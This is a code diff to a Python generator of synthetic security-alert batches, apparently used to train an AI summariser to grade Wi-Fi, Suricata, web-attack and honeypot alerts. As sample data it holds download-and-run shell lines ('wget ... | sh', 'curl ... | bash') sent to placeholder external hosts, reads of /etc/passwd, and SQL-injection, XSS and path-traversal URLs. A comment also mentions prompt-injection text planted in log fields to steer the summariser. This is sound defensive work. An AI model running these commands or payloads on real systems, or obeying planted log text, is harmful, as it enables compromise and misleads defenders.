@@ -19,7 +19,8 @@ no "last backup" wording in checks ("backup" is also a host name), fixed summary
 fixes (grounded next_step, known-good wording, capitalisation, "from the same address"). Every v2
 run under-escalated; v3 tests whether the contrast groups and extra routine days caused it.
 --profile v4 (Lakan v4, for new TRAINING data only; see vault note 26) is v2's sampling and wording plus:
-Kismet Wi-Fi scenarios (rules 100211-100217, agent lab-sensor) with home / nearby / untagged targets as
+Kismet Wi-Fi scenarios (rules 100211-100217, a multi-header storm, the sensor's own SSH polling; Cowrie and Galah honeypot scenarios;
+real-batch shapes: key order, 1-hour windows, Suricata description only, web probe sweeps;, agent lab-sensor) with home / nearby / untagged targets as
 contrast groups (plus a DEAUTHFLOOD-only "rejected" target, the home router turning away an unknown device, which is
 attention, and the kismet_rejected_vs_home group where a batch that also holds a home deauth flood is critical), lab-maintenance file changes (grub-btrfs after a snapshot and boot-chain changes, pacman
 transactions, systemd units added during setup work) as routine-versus-suspicious contrast pairs, the lab's
@@ -66,6 +67,12 @@ SURICATA_SIGS = [("ET SCAN Potential SSH Scan", 2), ("ET SCAN Nmap Scripting Eng
                  ("ET MALWARE Possible Cobalt Strike Beacon", 1), ("ET POLICY Outbound TOR Connection", 2),
                  ("ET EXPLOIT Possible Log4j RCE Attempt", 1), ("ET DNS Query to a *.top domain", 3),
                  ("ET POLICY curl User-Agent Outbound", 3)]
+# v4 adds these (the severity number is no longer shown to the model; it judges from the signature text)
+SURICATA_SIGS_V4 = [("SURICATA IPv4 wrong IP version", 3), ("SURICATA HTTP unable to match response to request", 3),
+                    ("SURICATA STREAM excessive retransmissions", 3),
+                    ("ET INFO Session Traversal Utilities for NAT (STUN Binding Request)", 3),
+                    ("ET SCAN Suspicious inbound to mySQL port 3306", 2), ("ET SCAN Suspicious inbound to PostgreSQL port 5432", 2),
+                    ("ET SCAN Potential VNC Scan 5900-5920", 2)]
 
 # Text an attacker might plant in a log field to steer an AI summariser.
 # marker = a phrase whose appearance in the model's output means the attack worked
@@ -98,6 +105,7 @@ V4_CONTEXT = 8192            # tokens for system prompt + batch + answer
 V4_ANSWER_TOKENS = 900       # reserved for the JSON answer (the deployed num_predict)
 V4_INJECT_TOKENS = 150       # head-room for one planted-injection entry added after fitting
 V4_BUSY_P = 0.15             # chance of a busy day (many web 404 entries on top of the usual scenarios)
+V4_HONEYPOT_P = 0.20         # chance that a (non-contrast) batch also holds a honeypot scenario
 V4_CONTRAST_P = 0.15         # v4 adds many contrast families, so a few more groups than v2's 0.115
 LAB_HOSTS = ["lab-a", "lab-b", "lab-c", "lab-sensor", "lab-compute"]   # Linux hosts of the lab (names only; addresses stay invented)
 WINDOWS_HOST = "win-pc"    # part-time Windows PC: no sudo, no pacman, often switched off
@@ -163,7 +171,17 @@ class World:
         return self.rng.choice(self.users)
 
 
+V4_FIELD_ORDER = ["src_ip", "user", "event", "url", "log", "path"]
+
+
 def alert(w, rid, desc, level, host, n=1, **fields):
+    if v4():   # key order of the real batches: n, time, agent, rule fields, then the extras
+        a = {"n": n, "time": ts(w.rng), "agent": host, **rule(rid, desc, level)}
+        f = {k: v for k, v in fields.items() if v is not None}
+        for k in V4_FIELD_ORDER + [k for k in f if k not in V4_FIELD_ORDER]:
+            if k in f:
+                a[k] = f[k]
+        return a
     a = {"time": ts(w.rng), "agent": host, **rule(rid, desc, level), "n": n}
     a.update({k: v for k, v in fields.items() if v is not None})
     return a
@@ -266,7 +284,62 @@ def sc_sudo_fail(w):
     return dict(alerts=al, look=[lk], routine=[], sev=2, entities={host, u}, injection=None)
 
 
+MONTHS = ["Jan", "Feb", "Mar", "Apr", "May", "Jun", "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"]
+WEB_UAS = ["Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+           "Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)", "python-requests/2.31.0",
+           "curl/8.4.0", "Mozilla/5.0 zgrab/0.x", "Go-http-client/1.1", "sqlmap/1.7.2#stable (https://sqlmap.org)"]
+PROBE_URLS = ["/wp-login.php", "/phpmyadmin/", "/.env", "/.git/config", "/admin/", "/cgi-bin/test.cgi", "/server-status",
+              "/actuator/health", "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", "/boot.ini", "/xmlrpc.php",
+              "/config.json", "/backup.zip", "/solr/admin/info/system", "/manager/html", "/.aws/credentials"]
+
+
+def web_log(w, ip, url, status, hhmm, ua):
+    """Combined-format access log line, cut to 120 characters like the batch's log field."""
+    rng = w.rng
+    d = f"{w.date[8:10]}/{MONTHS[int(w.date[5:7]) - 1]}/2026"
+    return (f'{ip} - - [{d}:{hhmm}:{rng.randint(0, 59):02d} +0000] "GET {url} HTTP/1.1" {status} '
+            f'{153 if status == 404 else rng.randint(1000, 9000)} "-" "{ua}"')[:120]
+
+
+def sc_web_attack_v4(w, success):
+    rng = w.rng
+    host = rng.choice([h for h in w.hosts if h.startswith("web")] or w.hosts)
+    ip, ua = ext_ip(rng), rng.choice(WEB_UAS)
+    success = rng.random() < 0.3 if success is None else success
+    url = rng.choice(WEB_PAYLOADS)
+    sweep = rng.random() < 0.5
+    n = rng.randint(1, 6) if sweep else rng.randint(5, 120)
+    al = [alert(w, "31103", "SQL injection attempt.", 7, host, n, src_ip=ip, url=url)]
+    ents = {host, ip, url}
+    if sweep and rng.random() < 0.5:
+        u = "/admin/config.php?cmd=cat%20/etc/passwd"
+        al.append(alert(w, "31104", "Common web attack.", 6, host, n, src_ip=ip, url=u)); ents.add(u)
+    if sweep and rng.random() < 0.4:
+        u = "/search?q=%3Cscript%3Ealert(1)%3C/script%3E"
+        al.append(alert(w, "31105", "XSS (Cross Site Scripting) attempt.", 6, host, n, src_ip=ip, url=u)); ents.add(u)
+    if sweep:
+        probes = rng.sample(PROBE_URLS, rng.randint(4, 10))
+        al += [alert(w, "31101", "Web server 400 error code.", 5, host, n, src_ip=ip, url=u) for u in probes]
+    else:
+        al.append(alert(w, "31151", "Multiple web server 400 error codes from same source ip.", 10, host, max(1, n // 10), src_ip=ip))
+    if success:
+        al.append(alert(w, "31106", "A web attack returned code 200 (success).", 6, host, rng.randint(1, 4), src_ip=ip, url=url))
+    for a in al:   # url is the last key of these alerts, so appending log keeps the real order
+        if "url" in a:
+            a["log"] = web_log(w, ip, a["url"], 200 if a["rule"] == "31106" else 404, a["time"], ua)
+    if success:
+        lk = look(f"Web attack from {ip} on {host}: an injection-style request to {url} returned 200", list(ents), None,
+                  f"inspect the application log for {url}, check what that endpoint does with its parameters, and block {ip} meanwhile")
+        return dict(alerts=al, look=[lk], routine=[], sev=3, entities=ents, injection=None)
+    what = (f"Web attack attempts from {ip} on {host} ({n} injection-style requests and a sweep of {len(probes)} probe URLs, all rejected)"
+            if sweep else f"Web attack attempts from {ip} on {host} ({n} injection-style requests, all rejected)")
+    lk = look(what, list(ents), "a scanner probing common vulnerabilities", f"confirm the responses were 4xx in the access log and consider blocking {ip}")
+    return dict(alerts=al, look=[lk], routine=[], sev=2, entities=ents, injection=None)
+
+
 def sc_web_attack(w, success=None):
+    if v4():
+        return sc_web_attack_v4(w, success)
     rng = w.rng
     host = rng.choice([h for h in w.hosts if h.startswith("web")] or w.hosts)
     ip = ext_ip(rng)
@@ -303,11 +376,25 @@ def sc_rootcheck(w):
 def sc_suricata(w, sig_sev=None):
     rng = w.rng
     host = w.host()
-    sig, sev = rng.choice(SURICATA_SIGS if sig_sev is None else [s for s in SURICATA_SIGS if s[1] == sig_sev])
+    sigs = SURICATA_SIGS + SURICATA_SIGS_V4 if v4() else SURICATA_SIGS
+    sig, sev = rng.choice(sigs if sig_sev is None else [s for s in sigs if s[1] == sig_sev])
     ip = ext_ip(rng)
     dest = w.host_ip[host]
     outbound = "Outbound" in sig or "DNS" in sig or "TOR" in sig
     src, dst = (dest, ip) if outbound else (ip, dest)
+    if v4():   # the real alert shows only the rendered signature, and often no address
+        shown = rng.random() < 0.7
+        al = [alert(w, "86601", f"Suricata: Alert - {sig}", 3, host, rng.randint(1, 12), src_ip=src if shown else None)]
+        al[0]["description"] = f"Suricata: Alert - {sig}"
+        ents = {host, sig} | ({ip} if shown else set())
+        if sev == 3:
+            return dict(alerts=al, look=[], routine=[f"low-severity Suricata protocol and policy alerts ({sig})"], sev=1, entities=ents, injection=None)
+        who = f" ({'to' if outbound else 'from'} {ip})" if shown else ""
+        lk = look(f"Suricata alert on {host}: {sig}{who}", list(ents), "a scanner" if "SCAN" in sig else None,
+                  (f"look at the matching eve.json entries for {ip} and what process on {host} opened the connection" if outbound else
+                   f"check whether {ip} reached anything on {host} and block it if the scan continues") if shown else
+                  f"look at the matching eve.json entries on {host} to see the source address and whether anything answered")
+        return dict(alerts=al, look=[lk], routine=[], sev=3 if sev == 1 else 2, entities=ents, injection=None)
     al = [alert(w, "86601", "Suricata: Alert - $(alert.signature)", 3, host, rng.randint(1, 12), src_ip=src, dst_ip=dst,
                 signature=sig, severity=sev)]
     ents = {host, ip, sig}
@@ -479,6 +566,8 @@ def make_batch(rng, idx, inject_rate):
     chosen = pick(rng, LOOK_SCENARIOS, n_look) + pick(rng, ROUTINE_SCENARIOS, n_rout)
     if v4() and rng.random() < V4_BUSY_P:
         chosen.append(sc_web_noise_many)
+    if v4() and rng.random() < V4_HONEYPOT_P:
+        chosen.append(rng.choice([sc_cowrie, sc_galah]))
     parts = [f(w) for f in chosen]
     return finish(rng, w, [f.__name__[3:] for f in chosen], parts, idx, inject_rate)
 
@@ -487,7 +576,7 @@ def batch_input(w, alerts):
     counts = {}
     for a in alerts:
         counts[a["rule"]] = counts.get(a["rule"], 0) + a["n"]
-    return {"date": w.date, "window_hours": 24, "agents": {h: w.host_ip[h] for h in w.hosts},
+    return {"date": w.date, "window_hours": getattr(w, "window_hours", 24), "agents": {h: w.host_ip[h] for h in w.hosts},
             "total_alerts": sum(counts.values()), "alerts": alerts}
 
 
@@ -519,6 +608,10 @@ def finish(rng, w, names, parts, idx, inject_rate, contrast=None):
     # order: critical items first, then by rule level
     looks.sort(key=lambda l: 0 if "prompt injection" in l["what"] else 1)
     alerts.sort(key=lambda a: a["time"])
+    if v4():
+        w.window_hours = 24 if rng.random() < 0.7 else 1
+        if w.window_hours == 1:
+            compress_times(rng, alerts)
     routine = list(dict.fromkeys(routine))
     inp = batch_input(w, alerts)
     target = {"severity": SEVERITIES[sev], "prompt_injection": inj is not None,
@@ -655,6 +748,17 @@ def lab_host(w):
     return w.rng.choice(here) if here else ensure_host(w, w.rng.choice(LAB_HOSTS))
 
 
+def compress_times(rng, alerts):
+    """window_hours 1: every alert falls inside one 1-3 minute span; the order of the (sorted) alerts is kept."""
+    base = rng.randint(0, 24 * 60 - 3)
+    offs = sorted(rng.randint(0, 2) for _ in alerts)
+    for a, o in zip(alerts, offs):
+        t = base + o
+        a["time"] = f"{t // 60:02d}:{t % 60:02d}"
+        if "log" in a:   # keep a web access-log timestamp consistent with the alert time
+            a["log"] = re.sub(r"(/\d{4}):\d\d:\d\d:(\d\d) \+0000\]", lambda m: f"{m.group(1)}:{a['time']}:{m.group(2)} +0000]", a["log"])
+
+
 def plus_minutes(hhmm, m):
     h, mi = int(hhmm[:2]), int(hhmm[3:])
     return f"{min(23, h + (mi + m) // 60):02d}:{(mi + m) % 60:02d}"
@@ -672,10 +776,10 @@ KISMET = {
     "DEAUTHFLOOD": ("100211", 10, "DENIAL", 10, (5, 60), "Kismet: deauthentication flood toward {mac}{tgt}, on channel {ch}.", (3, 2, 3)),
     "BCASTDISCON": ("100212", 10, "DENIAL", 10, (1, 10),
                     "Kismet: broadcast disconnect (all clients dropped) near {mac}{tgt}, on channel {ch}.", (3, 2, 3)),
-    "WPSBRUTE": ("100215", 10, "EXPLOIT", 10, (3, 40), "Kismet: excessive WPS events toward {mac}{tgt}, possible WPS PIN brute force.", (3, 2, 3)),
+    "WPSBRUTE": ("100215", 10, "EXPLOIT", 20, (3, 40), "Kismet: excessive WPS events toward {mac}{tgt}, possible WPS PIN brute force.", (3, 2, 3)),
     "CRYPTODROP": ("100216", 6, "SPOOF", 15, (1, 3),
                    "Kismet: a previously-encrypted SSID stopped advertising encryption near {mac}{tgt}.", (2, 2, 2)),
-    "APSPOOF": ("100213", 10, "SPOOF", 10, (1, 5), "Kismet: possible rogue or evil-twin access point: {text}.", (3, None, 3)),
+    "APSPOOF": ("100213", 10, "SPOOF", 15, (1, 5), "Kismet: possible rogue or evil-twin access point: {text}.", (3, None, 3)),
     "KARMAOUI": ("100217", 10, "SPOOF", 10, (1, 8),
                  "Kismet: a device is answering probes for any network name near {mac} (KARMA-style rogue AP).", (3, None, 3)),
 }
@@ -691,8 +795,52 @@ KISMET_TARGETS = {"home": "the home network", "nearby": "a nearby network (not c
 KISMET_SEV_COL = {"home": 0, "nearby": 1, "none": 2, "rejected": 1}
 
 
+KISMET_SSIDS = ["HomeNet", "Casa-5G", "WiFi-Home", "FamilyWiFi", "Netzwerk-2G", "lab-ap"]
+KISMET_CHANNELS = [1, 6, 11, 36, 44, 149, 157]
+
+
 def kismet_mac(rng):
-    return "02:00:5e:" + ":".join(f"{rng.randint(0, 255):02x}" for _ in range(3))   # locally administered, invented
+    if rng.random() < 0.08:   # the old invented range, kept rarely
+        return "02:00:5e:" + ":".join(f"{rng.randint(0, 255):02x}" for _ in range(3))
+    first = rng.randint(0, 255) & 0xFC   # unicast, globally administered: looks like a vendor OUI
+    return ":".join(f"{b:02x}" for b in [first] + [rng.randint(0, 255) for _ in range(5)])
+
+
+def kismet_channel(rng):
+    return 0 if rng.random() < 0.5 else rng.choice(KISMET_CHANNELS)
+
+
+def kismet_text(rng, header, mac):
+    """Kismet-native English for the log's text field (the 120-character cut falls inside it)."""
+    ssid = rng.choice(KISMET_SSIDS)
+    return rng.choice({
+        "DEAUTHFLOOD": ["Deauth/Disassociate flood on {mac} ({k} frames in one second)",
+                        "Deauth/Disassociate flood on {mac}, more than {k} packets per second",
+                        "Deauthentication flood directed at {mac} ({k} deauth frames)"],
+        "BCASTDISCON": ["IEEE80211 Access Point BSSID {mac} broadcast deauthentication or disassociation of all clients",
+                        "IEEE80211 Access Point BSSID {mac} sent a broadcast disassociation, all clients were dropped",
+                        "Broadcast deauthentication from BSSID {mac} to FF:FF:FF:FF:FF:FF"],
+        "WPSBRUTE": ["Excessive WPS messages seen from {mac} ({k} in 30 seconds), possible WPS PIN brute force",
+                     "Excessive WPS messages ({k} EAP-WSC exchanges) from {mac} to the access point",
+                     "Excessive WPS messages from {mac}: repeated M2/M2D handshakes, possible Reaver or Bully"],
+        "CRYPTODROP": ["IEEE80211 Access Point BSSID {mac} SSID \"{ssid}\" changed advertised encryption from WPA2-PSK to none",
+                       "IEEE80211 Access Point BSSID {mac} SSID \"{ssid}\" changed advertised encryption, was WPA2 now open",
+                       "IEEE80211 Access Point BSSID {mac} stopped advertising encryption for SSID \"{ssid}\""],
+        "APSPOOF": ["Unauthorized device ({mac}) advertising for SSID '{ssid}', matching APSPOOF rule {ssid}-allowed",
+                    "Unauthorized device ({mac}) advertising for SSID '{ssid}', matching APSPOOF rule home",
+                    "Unauthorized device ({mac}) advertising for SSID '{ssid}' is not in the allowed BSSID list, matching APSPOOF rule"],
+        "KARMAOUI": ["IEEE80211 Access Point BSSID {mac} appears to be responding to probes for multiple SSIDs (karma)",
+                     "IEEE80211 Access Point BSSID {mac} responding to probes for {k} different SSIDs (karma attack)",
+                     "IEEE80211 Access Point BSSID {mac} answering directed probes for multiple SSIDs, possible karma AP"],
+    }[header]).format(mac=mac, ssid=ssid, k=rng.randint(20, 400) if header != "KARMAOUI" else rng.randint(3, 12))
+
+
+def apspoof_phrase(rng, mac):
+    return rng.choice([f"unauthorized access point {mac} claiming the home SSID",
+                       f"unknown device {mac} advertising the name of the home network",
+                       f"{mac} advertises the home SSID but is not on the list of allowed access points",
+                       f"an access point {mac} copying the home network name",
+                       f"unrecognised BSSID {mac} broadcasting the home SSID"])
 
 
 def kismet_log(rng, header, cls, severity, text, mac, ch, tag):
@@ -734,7 +882,7 @@ def kismet_look(host, header, target, sev, mac):
     return look(what, [host, mac], inn, chk)
 
 
-def sc_kismet(w, header=None, target=None, mac=None):
+def sc_kismet(w, header=None, target=None, mac=None, n=None, poll=True):
     """One Kismet alert type. target: home / nearby / none; random by default (nearby is what Lab-sensor hears most)."""
     rng = w.rng
     header = header or rng.choice(list(KISMET))
@@ -745,12 +893,53 @@ def sc_kismet(w, header=None, target=None, mac=None):
         target = "none" if sevs[1] is None else rng.choices(["home", "nearby", "none"], [3, 4, 1])[0]
     sev = sevs[KISMET_SEV_COL[target]]
     host = ensure_host(w, KISMET_AGENT)
-    tag, mac, ch = KISMET_TARGETS[target], mac or kismet_mac(rng), rng.choice([0, 1, 6, 11, 36, 149, 157])
-    text = f"unauthorized access point {mac} claiming the home SSID" if header == "APSPOOF" else f"{header} from {mac}"
-    desc = template.format(mac=mac, tgt=f", {tag}" if tag else "", ch=ch, text=text)
-    al = [alert(w, rid, desc, level, host, rng.randint(n0, n1), log=kismet_log(rng, header, cls, ksev, text, mac, ch, tag))]
-    return dict(alerts=al, look=[kismet_look(host, header, target, sev, mac)], routine=[], sev=sev, entities={host, mac},
+    tag, mac, ch = KISMET_TARGETS[target], mac or kismet_mac(rng), kismet_channel(rng)
+    desc = template.format(mac=mac, tgt=f", {tag}" if tag else "", ch=ch, text=apspoof_phrase(rng, mac))
+    if n is None:   # small counts are common on the real sensor
+        n = rng.randint(1, min(4, n1)) if rng.random() < 0.5 else rng.randint(n0, n1)
+    al = [alert(w, rid, desc, level, host, n, log=kismet_log(rng, header, cls, ksev, kismet_text(rng, header, mac), mac, ch, tag))]
+    part = dict(alerts=al, look=[kismet_look(host, header, target, sev, mac)], routine=[], sev=sev, entities={host, mac},
                 injection=None, tag=f"kismet:{header}:{target}")
+    return with_polling(w, part, host) if poll else part
+
+
+def with_polling(w, part, host, p=0.5):
+    """With probability p add the sensor's own SSH polling (routine) to a Kismet part."""
+    rng = w.rng
+    if rng.random() >= p:
+        return part
+    ip = getattr(w, "poll_ip", None)
+    if ip is None:
+        ip = w.poll_ip = w.net + str(rng.randint(2, 250))
+    u = KISMET_AGENT
+    al = [alert(w, "5501", "PAM: Login session opened.", 3, host, rng.randint(4, 12), user=u),
+          alert(w, "5502", "PAM: Login session closed.", 3, host, rng.randint(4, 12), user=u),
+          alert(w, "5715", "sshd: authentication success.", 3, host, rng.randint(4, 12), src_ip=ip, user=u,
+                log=f"sshd[{rng.randint(1000, 9999)}]: Accepted publickey for {u} from {ip} port {rng.randint(1024, 65000)} ssh2")]
+    return {**part, "alerts": part["alerts"] + al,
+            "routine": part["routine"] + [f"the Kismet sensor's own SSH polling (PAM sessions for {u})"],
+            "entities": part["entities"] | {ip}}
+
+
+def sc_kismet_storm(w, poll=True):
+    """One batch with 4-6 different Kismet attack headers (and maybe the informational rule) on one target type."""
+    rng = w.rng
+    target = rng.choices(["home", "nearby", "none"], [3, 4, 1])[0]
+    host = ensure_host(w, KISMET_AGENT)
+    macs = [kismet_mac(rng) for _ in range(rng.randint(1, 3))]
+    parts = []
+    for h in rng.sample(list(KISMET), rng.randint(4, len(KISMET))):   # the table has 6 attack headers
+        eff = "none" if KISMET[h][6][1] is None else target   # APSPOOF and KARMAOUI are never tagged
+        parts.append(sc_kismet(w, h, eff, mac=rng.choice(macs), n=rng.randint(1, 4), poll=False))
+    if rng.random() < 0.5:
+        parts.append(sc_kismet_info(w, target=target, n=rng.randint(1, 3)))
+    attacks = [p for p in parts if p["look"]]
+    part = dict(alerts=[a for p in parts for a in p["alerts"]],
+                look=[l for p in sorted(attacks, key=lambda p: -p["sev"]) for l in p["look"]],
+                routine=list(dict.fromkeys(r for p in parts for r in p["routine"])),
+                sev=max(p["sev"] for p in attacks), entities=set().union(*(p["entities"] for p in parts)),
+                injection=None, tag=f"kismet:STORM:{target}")
+    return with_polling(w, part, host) if poll else part
 
 
 def sc_kismet_home_router(w, rejected=True, home=None, nearby=None):
@@ -767,26 +956,25 @@ def sc_kismet_home_router(w, rejected=True, home=None, nearby=None):
         bssid = w.kismet_home_bssid = kismet_mac(w.rng)
     parts, names = [], []
     if nearby:
-        parts.append(sc_kismet(w, "DEAUTHFLOOD", "nearby")); names.append("nearby")
+        parts.append(sc_kismet(w, "DEAUTHFLOOD", "nearby", poll=False)); names.append("nearby")
     if rejected:
-        parts.append(sc_kismet(w, "DEAUTHFLOOD", "rejected", mac=bssid)); names.append("rejected")
+        parts.append(sc_kismet(w, "DEAUTHFLOOD", "rejected", mac=bssid, poll=False)); names.append("rejected")
     if home:
-        parts.append(sc_kismet(w, "DEAUTHFLOOD", "home", mac=bssid)); names.append("home")
-    return dict(alerts=[a for p in parts for a in p["alerts"]], look=[l for p in sorted(parts, key=lambda p: -p["sev"]) for l in p["look"]], routine=[],
+        parts.append(sc_kismet(w, "DEAUTHFLOOD", "home", mac=bssid, poll=False)); names.append("home")
+    part = dict(alerts=[a for p in parts for a in p["alerts"]], look=[l for p in sorted(parts, key=lambda p: -p["sev"]) for l in p["look"]], routine=[],
                 sev=max(p["sev"] for p in parts), entities=set().union(*(p["entities"] for p in parts)), injection=None,
                 tag="kismet:homerouter:" + "+".join(names))
+    return with_polling(w, part, parts[0]["alerts"][0]["agent"])
 
 
-def sc_kismet_info(w, target=None):
+def sc_kismet_info(w, target=None, n=None):
     """Rule 100214: other Kismet alert types, informational whatever the target (the benign control). Real ones carry a
     target too, but it is not part of the description and falls past the 120-character log cut."""
     rng = w.rng
     target = target or rng.choice(["home", "nearby", "none"])
     host = ensure_host(w, KISMET_AGENT)
-    h, tag = rng.choice(KISMET_INFO_HEADERS), KISMET_TARGETS[target]
-    mac, ch = kismet_mac(rng), rng.choice([0, 1, 6, 11, 36, 149, 157])
-    al = [alert(w, "100214", f"Kismet: {h} Wi-Fi event, informational.", 3, host, rng.randint(1, 12),
-                log=kismet_log(rng, h, "SPOOF", rng.choice([5, 10, 15]), f"{h} event", mac, ch, tag))]
+    h = "CHANCHANGE" if rng.random() < 0.6 else rng.choice(KISMET_INFO_HEADERS)
+    al = [alert(w, "100214", f"Kismet: {h} Wi-Fi event, informational.", 3, host, n or rng.randint(1, 12))]   # the real ones carry no log
     return dict(alerts=al, look=[], routine=["Wi-Fi channel and encryption-setting events heard by the Kismet sensor"], sev=1,
                 entities={host}, injection=None, tag=f"kismet:INFO:{target}")
 
@@ -922,6 +1110,90 @@ def sc_web_noise_many(w):
                 tag="busy:web404")
 
 
+# --- honeypots (v4): the honeypot host is expected to be attacked, so these are never critical
+COWRIE_CMDS = ["uname -a", "cat /proc/cpuinfo", "whoami", "ls -la /tmp", "wget http://{dl}/x.sh -O- | sh",
+               "curl -s http://{dl}/bins.sh | bash", "cd /tmp; chmod +x .x; ./.x", "cat /etc/passwd", "free -m | grep Mem"]
+
+
+def honeypot_host(w):
+    return ensure_host(w, LAB_HOSTS[2])
+
+
+def cowrie_log(w, rng, ip, host):
+    return json.dumps({"session": f"{rng.getrandbits(48):012x}", "protocol": "ssh", "src_ip": ip, "src_port": rng.randint(1024, 65000),
+                       "dst_ip": w.host_ip[host], "dst_port": 2222}, separators=(",", ":"))[:120]
+
+
+def honeypot_look(what, ev, check):
+    return look(what, ev, "expected: the honeypot exists to be attacked", check)
+
+
+def sc_cowrie(w):
+    rng = w.rng
+    host, ip = honeypot_host(w), ext_ip(rng)
+    log = lambda: cowrie_log(w, rng, ip, host)
+    al = [alert(w, "100031", f"Cowrie: honeypot connection from {ip}.", 3, host, rng.randint(1, 20), src_ip=ip, log=log())]
+    kinds = []
+    if rng.random() < 0.6:
+        u = rng.choice(GUESSED_USERS + ["root", "admin"])
+        al.append(alert(w, "100032", f"Cowrie: honeypot failed login from {ip} as {u}.", 5, host, rng.randint(1, 15), src_ip=ip, log=log()))
+    if rng.random() < 0.25:
+        al.append(alert(w, "100036", f"Cowrie: honeypot brute force, 8 or more failed logins in 2 minutes from {ip}.", 10, host,
+                        rng.randint(1, 4), src_ip=ip, log=log())); kinds.append("brute force")
+    if rng.random() < 0.35:
+        al.append(alert(w, "100033", f"Cowrie: honeypot login as root from {ip} (fake shell).", 10, host, rng.randint(1, 3), src_ip=ip, log=log()))
+        kinds.append("root login")
+    if rng.random() < 0.3:
+        for c in rng.sample(COWRIE_CMDS, rng.randint(1, 3)):
+            cmd = c.format(dl=ext_ip(rng))
+            al.append(alert(w, "100034", f"Cowrie: command in a honeypot session from {ip}: {cmd}", 10, host, rng.randint(1, 3), src_ip=ip, log=log()))
+        kinds.append("commands")
+    if not kinds:
+        return dict(alerts=al, look=[], routine=[f"connections and failed logins on the Cowrie SSH honeypot on {host}"], sev=1,
+                    entities={host, ip}, injection=None, tag="honeypot:cowrie:routine")
+    lk = honeypot_look(f"{ip} attacked the Cowrie honeypot on {host} ({' / '.join(kinds)})", [host, ip],
+                       f"confirm nothing from {ip} reached a real host (search the other agents for {ip}) and note any new command or download URL")
+    return dict(alerts=al, look=[lk], routine=[], sev=2, entities={host, ip}, injection=None, tag="honeypot:cowrie:attack")
+
+
+GALAH_UAS = ["Nuclei - Open-source project (github.com/projectdiscovery/nuclei)", "zgrab/0.x", "sqlmap/1.7.2#stable (https://sqlmap.org)",
+             "Mozilla/5.00 (Nikto/2.1.6)"]
+GALAH_ATTACK_PATHS = ["/admin/config.php?id=1%27%20OR%201=1--%20", "/index.php?page=../../../../etc/passwd", "/search?q=%3Cscript%3Ealert(1)%3C/script%3E",
+                      "/cgi-bin/test.cgi?cmd=id", "/wp-admin/admin-ajax.php?action=x%27%20UNION%20SELECT%201--", "/api/v1/users?id=1%20OR%201=1"]
+
+
+def galah_log(rng, ok=True):
+    return json.dumps({"level": "info" if ok else "error", "msg": "successfulResponse" if ok else "failedResponse: returned 500 internal server error",
+                       "eventTime": f"2026-12-05T{rng.randint(0, 23):02d}:{rng.randint(0, 59):02d}:{rng.randint(0, 59):02d}Z",
+                       "srcIP": "x"}, separators=(",", ":"))[:120]
+
+
+def sc_galah(w):
+    rng = w.rng
+    host, ip = honeypot_host(w), ext_ip(rng)
+    al, kinds = [], []
+    if rng.random() < 0.6:
+        al.append(alert(w, "100041", f"Galah: web honeypot request from {ip}: GET {rng.choice(['/', '/index.html', '/login'])} (answered, cache).", 3, host, rng.randint(1, 25)))
+    if rng.random() < 0.5 or not al:
+        al.append(alert(w, "100042", f"Galah: web honeypot request from {ip}: GET /burst/{rng.randint(1, 9)} (no LLM answer: contentGenerationError, 500 sent).", 3, host, rng.randint(1, 25)))
+    if rng.random() < 0.4:
+        p = rng.choice(GALAH_ATTACK_PATHS)
+        al.append(alert(w, "100043", f"Galah: web attack request on the honeypot from {ip}: GET {p}", 6, host, rng.randint(1, 8), src_ip=ip, log=galah_log(rng)))
+        kinds.append("attack requests")
+    if rng.random() < 0.3:
+        al.append(alert(w, "100044", f"Galah: scanner user agent on the honeypot from {ip}: {rng.choice(GALAH_UAS)}", 6, host, rng.randint(1, 5)))
+        kinds.append("a scanner user agent")
+    if rng.random() < 0.2:
+        al.append(alert(w, "100046", f"Galah: web honeypot burst, 20 or more requests in 60 s from {ip}.", 8, host, rng.randint(1, 5), log=galah_log(rng, False)))
+        kinds.append("a request burst")
+    if not kinds:
+        return dict(alerts=al, look=[], routine=[f"ordinary requests to the Galah web honeypot on {host}"], sev=1,
+                    entities={host, ip}, injection=None, tag="honeypot:galah:routine")
+    lk = honeypot_look(f"{ip} attacked the Galah web honeypot on {host} ({', '.join(kinds)})", [host, ip],
+                       f"confirm nothing from {ip} reached a real host (search the other agents for {ip}) and note any new path or payload")
+    return dict(alerts=al, look=[lk], routine=[], sev=2, entities={host, ip}, injection=None, tag="honeypot:galah:attack")
+
+
 def kismet_variants(header, targets=("home", "nearby", "none")):
     return [[(sc_kismet, dict(header=header, target=t))] for t in targets]
 
@@ -973,7 +1245,7 @@ def apply_v4():
     """Lab host names, the v4 scenarios in the random mix and the v4 contrast groups (v1-v3 never call this)."""
     global HOSTS, LOOK_SCENARIOS, ROUTINE_SCENARIOS
     HOSTS = HOSTS + LAB_HOSTS + [WINDOWS_HOST]
-    LOOK_SCENARIOS = LOOK_SCENARIOS + [(sc_kismet, 2), (sc_kismet_home_router, 1), (sc_maint_grub, 1), (sc_maint_boot, 1), (sc_maint_pacman, 1), (sc_maint_unit, 1)]
+    LOOK_SCENARIOS = LOOK_SCENARIOS + [(sc_kismet, 2), (sc_kismet_storm, 2), (sc_kismet_home_router, 1), (sc_maint_grub, 1), (sc_maint_boot, 1), (sc_maint_pacman, 1), (sc_maint_unit, 1)]
     ROUTINE_SCENARIOS = ROUTINE_SCENARIOS + [(sc_kismet_info, 1), (sc_win_session, 1), (sc_win_off, 1)]
     CONTRAST_GROUPS.update(V4_CONTRAST_GROUPS)
 
